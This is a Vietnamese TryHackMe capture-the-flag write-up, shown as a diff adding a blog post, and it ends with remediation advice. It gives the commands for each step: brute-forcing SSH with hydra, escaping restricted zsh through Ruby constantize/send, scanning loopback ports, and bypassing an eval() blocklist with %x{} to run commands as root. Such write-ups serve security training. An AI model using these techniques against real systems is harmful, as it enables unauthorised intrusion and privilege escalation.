@@ -1,0 +1,166 @@
+---
+title: 'Red Stone One Carat'
+description: 'Brute-force SSH lọc theo gợi ý rơi vào restricted zsh; một script Ruby dùng constantize giúp thoát ra, và một Ruby eval() service chạy bằng root với blocklist ký tự thiếu sót bị bypass bằng %x{} để lên root.'
+date: 2026-03-29
+platform: tryhackme
+room: 'Red Stone One Carat'
+roomUrl: 'https://tryhackme.com/room/redstoneonecarat'
+difficulty: medium
+tags:
+  - 'linux'
+  - 'privesc'
+  - 'password-cracking'
+  - 'rce'
+  - 'command-injection'
+vulnClasses:
+  - 'weak credentials'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Red Stone One Carat — Thoát restricted zsh, rồi bypass eval() blocklist để lên root**
+
+_Một walkthrough cho phòng "Red Stone One Carat" của TryHackMe: một gợi ý của phòng thu hẹp việc crack mật khẩu SSH, đưa ta vào một restricted zsh. Một script Ruby bỏ quên gọi_ _`constantize`_ _cho phép ta phá ra ngoài, và một Ruby service chạy bằng root trên loopback đang_ _`eval()`_ _input của ta sau một blocklist ký tự hở sườn — trao cho ta root._
+
+> Red Stone One Carat là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Mật khẩu đã crack và cả hai flag được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Phòng gợi ý mật khẩu chứa `bu` → `grep bu rockyou.txt` + `hydra` crack SSH cho user **noraj** → đăng nhập rơi vào **restricted zsh (rzsh)** với `PATH=/home/noraj/bin` → enumerate bằng globbing của shell (`echo *`) và đọc user flag bằng `echo "$(<user.txt)"` → `~/bin/test.rb` dùng Ruby `constantize` + `send` (**unsafe reflection**) để gọi bất kỳ method nào, ta dùng nó để sinh một shell không bị hạn chế và khôi phục `PATH` → một Ruby service chạy bằng root trên `127.0.0.1:31547` `eval()` từng dòng sau một **blocklist ký tự** quên mất `%` → cú pháp `%x{...}` của Ruby không cần ký tự cấm nào → `%x{cat /root/*}` chạy **bằng root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Chỉ một cổng mở, nên mọi thứ phải đi qua SSH:
+
+```text
+22/tcp  OpenSSH 7.6p1 Ubuntu
+```
+
+### **Bước 1 — crack SSH bằng wordlist lọc theo gợi ý**
+
+Phòng cho biết mật khẩu chứa `bu`. Lọc rockyou xuống chỉ còn các ứng viên đó biến một cuộc brute force vô vọng thành nhanh chóng:
+
+```text
+grep "bu" ~/rockyou.txt > wordlists.txt
+hydra -l noraj -P wordlists.txt ssh://$IP
+# [22][ssh] host: $IP   login: noraj   password: <redacted>
+```
+
+### **Bước 2 — sống sót trong restricted zsh, lấy user flag**
+
+Đăng nhập rơi vào `/bin/rzsh` với `PATH` bị cắt cụt — không có `ls`, `id`, hay `whoami`:
+
+```text
+red-stone-one-carat% echo $SHELL   # /bin/rzsh
+red-stone-one-carat% echo $PATH    # /home/noraj/bin
+```
+
+Các builtin của shell vẫn chạy. Globbing thay cho `ls`, và here-string read thay cho `cat`:
+
+```text
+red-stone-one-carat% echo *                 # bin user.txt
+red-stone-one-carat% echo ./.*              # .hint.txt .zshrc .cache ...
+red-stone-one-carat% echo "$(<user.txt)"    # THM{<redacted>}
+red-stone-one-carat% echo "$(<.hint.txt)"   # Maybe take a look at local services.
+```
+
+### **Bước 3 — unsafe reflection trong một helper Ruby phá cũi**
+
+`~/bin` chứa binary của restricted shell và một script Ruby nhỏ:
+
+```text
+red-stone-one-carat% echo "$(<bin/test.rb)"
+#!/usr/bin/ruby
+require 'rails'
+if ARGV.size == 3
+    klass = ARGV[0].constantize
+    obj = klass.send(ARGV[1].to_sym, ARGV[2])
+else
+    puts File.read(__FILE__)
+end
+```
+
+<Callout type="insight">
+
+`String#constantize` biến một chuỗi do kẻ tấn công cung cấp thành một class Ruby thật, và `send` sau đó gọi một method tùy ý trên class đó với tham số của ta. Đó là **unsafe reflection**: `test.rb Kernel exec /bin/zsh` trở thành `Kernel.exec("/bin/zsh")`. Ta dùng nó để sinh một shell _bên ngoài_ môi trường bị hạn chế, rồi đặt lại một `PATH` bình thường để các system binary hoạt động trở lại.
+
+</Callout>
+
+```text
+red-stone-one-carat% test.rb Kernel exec '/bin/zsh'
+red-stone-one-carat% export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+```
+
+### **Bước 4 — tìm service root mà gợi ý đã chỉ**
+
+Với một `PATH` hoạt động, quét loopback để tìm "local services" mà gợi ý nhắc tới:
+
+```text
+nc -zvnw 1 127.0.0.1 1-65535
+# ... 31547 open
+nc 127.0.0.1 31547
+$ whoami
+# undefined local variable or method `whoami' for main:Object
+```
+
+Lỗi đó chính là dấu hiệu: service là một Ruby REPL — nó đang `eval()` mọi thứ ta gửi.
+
+### **Bước 5 — bypass eval() blocklist bằng** **`%x{}`** **→ root**
+
+Service từ chối một tập ký tự, ta dò ra bằng cách thử từng byte một:
+
+```text
+$ File.read('/etc/passwd')
+Forbidden character
+# banned: ` ( ) [ ] . ' " < >
+```
+
+Blocklist giết các cách hiển nhiên để gọi method hay chạy lệnh — nhưng nó không bao giờ cấm `%`. Cú pháp `%x{...}` của Ruby là một command-execution literal (anh em sinh đôi của backtick) và không cần ký tự cấm nào:
+
+```text
+$ %x{id}
+# uid=0(root) gid=0(root) groups=0(root)
+$ %x{cat /root/*}
+# THM{<redacted>}   (+ the service's own server.rb source)
+```
+
+Service chạy bằng **root**, nên `%x{...}` là thực thi lệnh tùy ý với quyền root — kết thúc. Đọc `/root/*` cũng đổ ra `server.rb`, xác nhận sink: `client.puts eval(line)` chỉ được canh bằng một regex blocklist.
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — local root qua một eval() service.** Một listener chạy bằng root mà `eval()` input không tin cậy là RCE với quyền root cho bất kỳ ai chạm được loopback; kết hợp với mật khẩu SSH yếu và restricted shell phá được, máy đi từ một gợi ý một từ tới root. Sink `eval()` ước tính khoảng **CVSS 3.1 8.8** (`AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`) một khi chạm được. Restricted shell và blocklist ký tự đều là obscurity thuần túy — không cái nào trụ được.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Không bao giờ** **`eval()`** **input mạng.** Một blocklist "ký tự nguy hiểm" không phải sandbox — `%x{}`, `__send__`, và hàng chục dạng khác đều lọt. Hãy parse một tập lệnh cố định, và không bao giờ chạy service đó bằng root.
+2. **Tránh** **`constantize`\*\***/\***\*`send`** **trên chuỗi của kẻ tấn công.** Ánh xạ tường minh các hành động được phép; reflection không giới hạn chính là thực thi mã.
+3. **Restricted shell không phải ranh giới bảo mật.** Nếu bất kỳ binary nào chạm được (ruby, một mục PATH bạn kiểm soát) có thể sinh tiến trình, củi coi như biến mất. Đừng dựa vào rzsh/rbash để giam một người dùng.
+4. **Áp mật khẩu SSH mạnh** (hoặc chỉ dùng key); một từ crack được cộng một gợi ý công khai không phải rào cản.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Blocklist luôn thua.** Service cấm quote, dấu chấm, ngoặc, backtick nhưng quên `%` — một ký tự sót là toàn bộ exploit. Hãy allow-list, đừng deny-list.
+- **Restricted shell bị thoát bằng chính thứ nó để lại trên** **`PATH`\*\***.\*\* Một trình thông dịch duy nhất (Ruby, Python, Perl) là một cú break-out trọn vẹn.
+- **Service chỉ nghe loopback vẫn là bề mặt tấn công** một khi bạn có chỗ đứng — luôn quét `127.0.0.1` sau khi đặt chân.
+- **Gợi ý là thông tin tình báo.** "Mật khẩu chứa `bu`" cắt rockyou từ hàng triệu xuống hàng nghìn; "xem các local service" chỉ thẳng ra con đường privesc.
+
+Cảm ơn bạn đã đọc. Red Stone One Carat là một bài học gọn về obscurity nhiều lớp — một restricted shell, một wordlist lọc, và một blocklist ký tự — không cái nào trụ được trước một mẹo Ruby chọn đúng.
